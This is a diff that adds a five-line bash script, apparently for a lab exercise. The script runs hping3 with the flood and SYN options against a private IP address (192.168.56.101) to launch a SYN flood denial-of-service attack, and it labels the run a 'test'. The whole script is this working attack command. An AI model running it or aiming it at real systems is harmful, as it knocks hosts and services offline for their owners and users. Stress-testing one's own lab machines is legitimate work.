@@ -1,0 +1,5 @@
+#!/bin/bash
+TARGET="192.168.56.101"
+
+echo "[+] Starting SYN Flood test..."
+sudo hping3 -S --flood -V $TARGET
